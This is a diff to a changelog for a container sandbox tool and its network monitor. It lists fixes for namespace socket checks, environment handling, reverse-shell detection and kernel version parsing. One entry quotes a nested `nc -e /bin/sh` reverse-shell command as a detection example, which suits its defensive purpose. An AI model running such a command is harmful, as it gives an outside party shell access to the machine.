@@ -13,6 +13,7 @@
 
 ### Bug Fixes
 
+- [Bug Fix] **The network monitor reads the sockets of a network namespace no thread is in** — a process can open a socket in a new network namespace and return to the container's own with `setns()`; the socket keeps that namespace alive and is now checked like any other. The monitor finds such sockets with one `incus exec` per poll that runs the container's `python3` (the image has it); without it, those sockets stay unchecked.
 - [Bug Fix] **Container environment values coi sets stay off the host `incus` command line** — the tool's environment, a declared tool's `[env]` and the locked git identity go to Incus in one `incus config edit` read from stdin, not as `incus config set` arguments.
 - [Bug Fix] **A reverse shell in a quoted nested shell payload is detected** — the monitor read the payload of a shell run inside another shell's `-c` code (`bash -c "sh -c 'nc -e /bin/sh host 4444'"`) with its quotes, so it missed a quoted `nc -e` and read a benign `ruby -E UTF-8 s.rb tcp` as a `ruby -e` one-liner. It now removes the payload's quotes as the shell does.
 - [Bug Fix] **The kernel version check reads Debian and Raspberry Pi OS kernels** — a release with a `+` suffix (`6.12.38+deb13-amd64`, `6.12.25+rpt-rpi-v8`) failed to parse, so `coi health` reported "Could not parse kernel version" and the startup check for kernels older than 5.15 was skipped.
